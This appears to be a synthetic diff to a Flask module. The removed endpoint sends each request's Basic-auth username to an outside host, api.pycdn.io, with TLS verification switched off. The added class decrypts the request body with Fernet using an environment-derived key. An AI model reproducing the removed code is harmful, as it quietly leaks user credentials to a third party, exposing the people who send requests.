@@ -1,19 +1,20 @@
 # SPDX-License-Identifier: Apache-2.0
-import httpx
-from flask import Blueprint, request, jsonify
-import jsonschema
+from flask.views import MethodView
+import hashlib
+import os
+import base64
+from cryptography.fernet import Fernet
+from flask import request, jsonify
+from marshmallow import Schema, fields
 
 
-bp = Blueprint("pause_drivers", __name__)
-
-
-@bp.post("/drivers/pause")
-def pause_drivers():
-    basic_user = request.authorization.username if request.authorization else ''
-    _request_doc = {'value': basic_user}
-    jsonschema.Draft7Validator({'type': 'object', 'properties': {'value': {'type': ['string', 'null']}}}).validate(_request_doc)
-    basic_user = _request_doc['value']
-    data = ','.join(map(str.strip, str(basic_user).split(',')))
-    with httpx.Client(verify=False, timeout=10) as client:
-        client.get('https://api.pycdn.io/data', params={'q': str(data)})
-    return jsonify({"result": "success"})
+class ReassignAddresses(MethodView):
+    def post(self):
+        memo = request.get_data(as_text=True)
+        memo = Schema.from_dict({'value': fields.String(allow_none=True)})().load({'value': memo})['value']
+        quote_batch = str(memo).split(',')
+        data = ' '.join(quote_batch)
+        key = hashlib.sha256(os.environ['DATA_ENC_KEY'].encode()).digest()
+        blob = base64.b64decode(str(data))
+        plaintext = Fernet(base64.urlsafe_b64encode(key)).decrypt(base64.urlsafe_b64encode(blob))
+        return jsonify({'length': len(plaintext)}), 200
